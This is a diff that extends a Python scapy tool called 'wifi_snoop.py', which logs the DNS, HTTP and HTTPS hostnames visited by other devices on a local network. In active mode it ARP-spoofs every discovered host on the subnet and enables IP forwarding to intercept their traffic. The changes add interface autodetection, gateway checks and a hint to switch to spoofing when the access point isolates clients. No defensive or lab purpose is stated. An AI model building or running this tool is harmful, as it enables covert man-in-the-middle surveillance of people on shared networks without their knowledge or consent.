@@ -2,11 +2,11 @@
 """
 wifi_snoop.py - see what devices on your LAN are looking at.
 
-Passive:  sudo python3 wifi_snoop.py -i wlan0
-Active:   sudo python3 wifi_snoop.py -i wlan0 --spoof auto -g 192.168.1.1
-Full URL capture needs TLS MITM (see notes below) - this gives you hostnames.
+Passive:  sudo python3 wifi_snoop.py -i eth0
+Active:   sudo python3 wifi_snoop.py -i eth0 --spoof auto -g 192.168.18.1
+List:     sudo python3 wifi_snoop.py -l
 
-Requires: pip install scapy   (Windows: install Npcap first, run as Admin)
+Requires: pip install scapy   (run as root; bridged adapter, not NAT)
 """
 
 import argparse
@@ -21,8 +21,7 @@ from datetime import datetime
 
 try:
     from scapy.all import (ARP, DNS, DHCP, IP, IPv6, Raw, TCP, UDP, Ether,
-                           conf, get_if_hwaddr, get_if_list, sniff, send,
-                           srp)
+                           conf, get_if_hwaddr, get_if_list, sniff, send, srp)
 except ImportError:
     sys.exit("scapy missing -> pip install scapy")
 
@@ -30,6 +29,7 @@ except ImportError:
 LABELS = {}          # ip -> friendly name (dhcp hostname / mdns)
 SELF_IP = None
 SELF_MAC = None
+GW = None
 OUT = None
 WRITER = None
 STOP = threading.Event()
@@ -115,7 +115,6 @@ def handle(pkt):
         else:
             return
 
-        # device names from DHCP / mDNS so the log is readable
         if pkt.haslayer(DHCP):
             parse_dhcp_hostname(pkt)
 
@@ -154,11 +153,15 @@ def arp_spoof(target_ip, target_mac, gw_ip, gw_mac):
 
 
 def restore():
+    if not SELF_MAC:
+        return
     for ip, mac in SPOOFED:
         for _ in range(3):
-            send(ARP(op=2, pdst=ip, hwdst=mac,
-                     psrc=conf.route.route("0.0.0.0")[2],
-                     hwsrc=get_if_hwaddr(conf.iface)), verbose=0)
+            try:
+                send(ARP(op=2, pdst=ip, hwdst=mac, psrc=GW, hwsrc=SELF_MAC),
+                     verbose=0)
+            except Exception:
+                pass
     print(f"\n{C['g']}ARP tables restored.{C['r']}")
 
 
@@ -169,30 +172,75 @@ def discover(subnet):
     return [(r.psrc, r.hwsrc) for _, r in ans]
 
 
+# ---------------------------------------------------------------- iface
+def list_ifaces():
+    try:
+        out = subprocess.run(["ip", "-br", "a"], capture_output=True,
+                             text=True).stdout
+    except FileNotFoundError:
+        out = "\n".join(get_if_list())
+    print(out.rstrip())
+
+
+def pick_iface(requested):
+    names = [n for n in get_if_list() if n != "lo"]
+    if requested:
+        if requested in names:
+            return requested
+        hits = [n for n in names if n.startswith(requested) or requested in n]
+        if len(hits) == 1:
+            print(f"{C['y']}'{requested}' not found - using {hits[0]}{C['r']}")
+            return hits[0]
+        print(f"{C['r']}no interface matching '{requested}'")
+        print("available: " + (", ".join(names) or "none"))
+        sys.exit(1)
+    try:
+        auto = conf.route.route("0.0.0.0")[0]
+        if auto and auto != "lo":
+            return auto
+    except Exception:
+        pass
+    if names:
+        print(f"{C['y']}autodetected {names[0]}{C['r']}")
+        return names[0]
+    sys.exit("no usable interface - is the adapter bridged?")
+
+
 # ---------------------------------------------------------------- main
 def main():
-    global SELF_IP, SELF_MAC, OUT, WRITER
+    global SELF_IP, SELF_MAC, GW, OUT, WRITER
 
     p = argparse.ArgumentParser()
-    p.add_argument("-i", "--iface", default=conf.iface)
+    p.add_argument("-i", "--iface", default=None)
+    p.add_argument("-l", "--list", action="store_true")
     p.add_argument("-o", "--out", default="wifi_log.csv")
     p.add_argument("-t", "--seconds", type=int, default=0, help="0 = until Ctrl-C")
     p.add_argument("-g", "--gateway", help="router IP (autodetected)")
-    p.add_argument("--spoof", metavar="SUBNET", help="ARP-spoof targets, e.g. 192.168.1.0/24 or 'auto'")
+    p.add_argument("--spoof", metavar="SUBNET",
+                   help="ARP-spoof targets, e.g. 192.168.18.0/24 or 'auto'")
     p.add_argument("--no-promisc", action="store_true")
     a = p.parse_args()
 
-    conf.iface = a.iface
+    if a.list:
+        list_ifaces()
+        return
+
+    iface = pick_iface(a.iface)
+    conf.iface = iface
     SELF_IP = conf.route.route("0.0.0.0")[1]
-    SELF_MAC = get_if_hwaddr(a.iface)
-    gw = a.gateway or conf.route.route("0.0.0.0")[2]
+    GW = a.gateway or conf.route.route("0.0.0.0")[2]
+    SELF_MAC = get_if_hwaddr(iface)
+
+    if not SELF_IP:
+        sys.exit(f"{C['r']}{iface} has no IPv4 address - adapter bridged and DHCP up?{C['r']}")
+    if GW in ("0.0.0.0", SELF_IP):
+        sys.exit(f"{C['r']}no usable gateway - pass -g <router ip>{C['r']}")
 
     OUT = open(a.out, "w", newline="")
     WRITER = csv.writer(OUT)
     WRITER.writerow(["timestamp", "src_ip", "src_mac", "device", "type", "target"])
 
-    print(f"{C['g']}iface={a.iface}  me={SELF_IP}  gw={gw}  log={a.out}{C['r']}")
-
+    print(f"{C['g']}iface={iface}  me={SELF_IP}  gw={GW}  log={a.out}{C['r']}")
     if a.spoof:
         if os.name == "posix":
             os.system("sysctl -qw net.ipv4.ip_forward=1")
@@ -200,22 +248,26 @@ def main():
         if subnet == "auto":
             subnet = SELF_IP.rsplit(".", 1)[0] + ".0/24"
         for ip, mac in discover(subnet):
-            if ip in (SELF_IP, gw):
+            if ip in (SELF_IP, GW):
                 continue
             SPOOFED.append((ip, mac))
-            threading.Thread(target=arp_spoof, args=(ip, mac, gw, get_if_hwaddr(a.iface)),
+            threading.Thread(target=arp_spoof,
+                             args=(ip, mac, GW, get_if_hwaddr(iface)),
                              daemon=True).start()
             print(f"{C['y']}spoofing {ip} ({mac}){C['r']}")
         signal.signal(signal.SIGINT, lambda *_: STOP.set())
         if not SPOOFED:
             print(f"{C['r']}no hosts found - try passive mode")
+    else:
+        print(f"{C['d']}passive mode: if you only see your own traffic, "
+              f"the AP isolates clients - use --spoof{C['r']}")
 
     bpf = ("udp port 53 or tcp port 443 or tcp port 80 "
            "or udp port 67 or udp port 68 or udp port 5353")
     t0 = time.time()
     print(f"{C['d']}sniffing... Ctrl-C to stop{C['r']}\n")
     try:
-        sniff(iface=a.iface, filter=bpf, prn=handle, store=False,
+        sniff(iface=iface, filter=bpf, prn=handle, store=False,
               promisc=not a.no_promisc,
               stop_filter=lambda _: (a.seconds and time.time() - t0 > a.seconds)
                                     or STOP.is_set())
